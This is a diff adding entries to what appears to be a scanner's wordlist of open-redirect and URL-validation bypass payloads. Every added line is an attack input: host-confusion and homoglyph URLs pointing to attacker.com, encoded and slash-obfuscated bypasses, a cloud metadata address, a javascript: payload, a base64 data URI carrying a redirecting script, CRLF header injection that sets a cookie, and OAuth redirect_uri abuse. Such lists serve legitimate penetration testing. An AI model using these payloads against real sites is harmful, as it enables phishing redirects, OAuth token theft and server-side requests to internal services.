@@ -235,3 +235,45 @@ https://attacker.com%3f.trusted.com
 http://0x7f000001
 http://127.0.0.1%2f@attacker.com
 //google.com%2f%2f..%2f%2fattacker.com
+
+# ── WHITELIST / HOST CONFUSION (target.com must be replaced at runtime by scanner) ──
+https://target.com.attacker.com
+https://target.com@attacker.com
+https://attacker.com#target.com
+https://attacker.com?target.com
+https://attacker.com\@target.com
+https://attacker.com/target.com
+https://attacker.com%2f%2e%2e
+https://target.com%2520attacker.com
+https://target%E3%80%82com
+https://attacker.com%00target.com
+https://attacker.com%0a.target.com
+
+# ── BACKSLASH / SLASH OBFUSCATION ──
+https:/\attacker.com
+//\/attacker.com
+
+# ── ENCODING BYPASS (double / unicode / idn) ──
+%68%74%74%70%73%3a%2f%2fattacker.com
+https://%61%74%74%61%63%6b%65%72.com
+https://ⓐⓣⓣⓐⓒⓚⓔⓡ.com
+https://аttacker.com
+http://①②⑥.①.①.①
+http://[::ffff:169.254.169.254]
+
+# ── SCHEME CONFUSION / DATA / JS ──
+javascript:alert(document.domain)
+data:text/html;base64,PHNjcmlwdD5sb2NhdGlvbj0nLy9hdHRhY2tlci5jb20nPC9zY3JpcHQ+
+mailto:x@attacker.com
+
+# ── CRLF-CHAINED REDIRECT ──
+/%0d%0aLocation:%20https://attacker.com
+https://target.com/%0d%0aLocation:https://attacker.com
+/redirect?url=https://attacker.com%0d%0aSet-Cookie:session=evil
+
+# ── OAUTH / SSO redirect_uri ABUSE ──
+https://attacker.com/.target.com
+https://target.com.evil.com/oauth/callback
+https://target.com/redirect?next=//attacker.com
+//attacker.com/%2e%2e%2f%2e%2e
+///\;@attacker.com
